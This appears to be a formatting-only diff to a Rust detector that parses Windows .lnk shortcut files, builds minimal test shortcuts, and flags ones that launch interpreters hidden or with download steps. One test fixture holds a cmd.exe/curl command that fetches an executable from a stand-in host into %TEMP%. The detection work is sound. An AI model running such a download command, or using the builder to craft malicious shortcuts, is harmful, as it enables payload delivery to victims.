@@ -38,12 +38,14 @@ pub fn looks_like_lnk(bytes: &[u8]) -> bool {
     }
     // CLSID at offset 4: 01 14 02 00 00 00 00 00 C0 00 00 00 00 00 00 46
     bytes[4..20]
-        == [0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x46]
+        == [
+            0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00,
+            0x00, 0x46,
+        ]
 }
 
 fn read_u16(b: &[u8], at: usize) -> Option<u16> {
-    b.get(at..at + 2)
-        .map(|s| u16::from_le_bytes([s[0], s[1]]))
+    b.get(at..at + 2).map(|s| u16::from_le_bytes([s[0], s[1]]))
 }
 
 fn read_u32(b: &[u8], at: usize) -> Option<u32> {
@@ -239,11 +241,7 @@ const DOWNLOAD_MARKERS: &[&str] = &[
 fn analyze(details: &mut LnkDetails) {
     let haystack = format!(
         "{} {} {} {} {}",
-        details.target,
-        details.arguments,
-        details.relative_path,
-        details.working_dir,
-        details.name
+        details.target, details.arguments, details.relative_path, details.working_dir, details.name
     )
     .to_lowercase();
 
@@ -256,9 +254,7 @@ fn analyze(details: &mut LnkDetails) {
         // actual download verb / URL payload.
         if hidden.is_some() || downloader.is_some() {
             let why = if hidden.is_some() && downloader.is_some() {
-                format!(
-                    "invokes `{interp}` with a hidden window and download semantics"
-                )
+                format!("invokes `{interp}` with a hidden window and download semantics")
             } else if hidden.is_some() {
                 format!("invokes `{interp}` with a hidden window")
             } else {
@@ -283,31 +279,34 @@ pub fn inspect(bytes: &[u8]) -> Option<LnkDetails> {
 /// Build a minimal but valid ShellLink with the given target/args.
 /// (Used by tests and by the in-memory simulator.)
 pub fn build_lnk(target: &str, args: &str) -> Vec<u8> {
-        let mut out = Vec::new();
-        out.extend_from_slice(&0x4Cu32.to_le_bytes()); // header size
-        out.extend_from_slice(&[0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x46]); // CLSID
-        let flags = LINKFLAGS_HAS_RELPATH | LINKFLAGS_HAS_ARGS | LINKFLAGS_IS_UNICODE;
-        out.extend_from_slice(&flags.to_le_bytes());
-        out.extend_from_slice(&0u32.to_le_bytes()); // file attributes
-        out.extend_from_slice(&[0u8; 24]); // CreationTime + AccessTime + WriteTime
-        out.extend_from_slice(&0u32.to_le_bytes()); // file size
-        out.extend_from_slice(&0u32.to_le_bytes()); // icon index
-        out.extend_from_slice(&1u32.to_le_bytes()); // show command
-        out.extend_from_slice(&0u16.to_le_bytes()); // hotkey
-        out.extend_from_slice(&[0u8; 10]); // Reserved1(4) + Reserved2(4) + Reserved3(2)
-        assert_eq!(out.len(), 76, "ShellLinkHeader must be exactly 76 bytes");
-        // StringData: RelPath then Args (unicode, char counts)
-        let rel: Vec<u16> = target.encode_utf16().collect();
-        out.extend_from_slice(&(rel.len() as u16).to_le_bytes());
-        for u in rel {
-            out.extend_from_slice(&u.to_le_bytes());
-        }
-        let arg: Vec<u16> = args.encode_utf16().collect();
-        out.extend_from_slice(&(arg.len() as u16).to_le_bytes());
-        for u in arg {
-            out.extend_from_slice(&u.to_le_bytes());
-        }
-        out
+    let mut out = Vec::new();
+    out.extend_from_slice(&0x4Cu32.to_le_bytes()); // header size
+    out.extend_from_slice(&[
+        0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x46,
+    ]); // CLSID
+    let flags = LINKFLAGS_HAS_RELPATH | LINKFLAGS_HAS_ARGS | LINKFLAGS_IS_UNICODE;
+    out.extend_from_slice(&flags.to_le_bytes());
+    out.extend_from_slice(&0u32.to_le_bytes()); // file attributes
+    out.extend_from_slice(&[0u8; 24]); // CreationTime + AccessTime + WriteTime
+    out.extend_from_slice(&0u32.to_le_bytes()); // file size
+    out.extend_from_slice(&0u32.to_le_bytes()); // icon index
+    out.extend_from_slice(&1u32.to_le_bytes()); // show command
+    out.extend_from_slice(&0u16.to_le_bytes()); // hotkey
+    out.extend_from_slice(&[0u8; 10]); // Reserved1(4) + Reserved2(4) + Reserved3(2)
+    assert_eq!(out.len(), 76, "ShellLinkHeader must be exactly 76 bytes");
+    // StringData: RelPath then Args (unicode, char counts)
+    let rel: Vec<u16> = target.encode_utf16().collect();
+    out.extend_from_slice(&(rel.len() as u16).to_le_bytes());
+    for u in rel {
+        out.extend_from_slice(&u.to_le_bytes());
+    }
+    let arg: Vec<u16> = args.encode_utf16().collect();
+    out.extend_from_slice(&(arg.len() as u16).to_le_bytes());
+    for u in arg {
+        out.extend_from_slice(&u.to_le_bytes());
+    }
+    out
 }
 
 #[cfg(test)]
@@ -338,12 +337,18 @@ mod tests {
 
     #[test]
     fn curl_downloader_detected() {
-        let lnk = build_lnk(r"C:\Windows\System32\cmd.exe", "/c curl http://evil.example/x.exe -o %TEMP%\\x.exe");
+        let lnk = build_lnk(
+            r"C:\Windows\System32\cmd.exe",
+            "/c curl http://evil.example/x.exe -o %TEMP%\\x.exe",
+        );
         let details = inspect(&lnk).expect("parses");
         let reason = details.suspicious_reason.expect("must be suspicious");
         // The interpreter hit is `cmd.exe`; the downloader verb (curl/http)
         // is what arms the detection.
-        assert!(reason.contains("cmd.exe") || reason.contains("curl"), "reason: {reason}");
+        assert!(
+            reason.contains("cmd.exe") || reason.contains("curl"),
+            "reason: {reason}"
+        );
         assert!(reason.contains("fetch"), "reason: {reason}");
         assert!(details.arguments.to_lowercase().contains("curl"));
     }
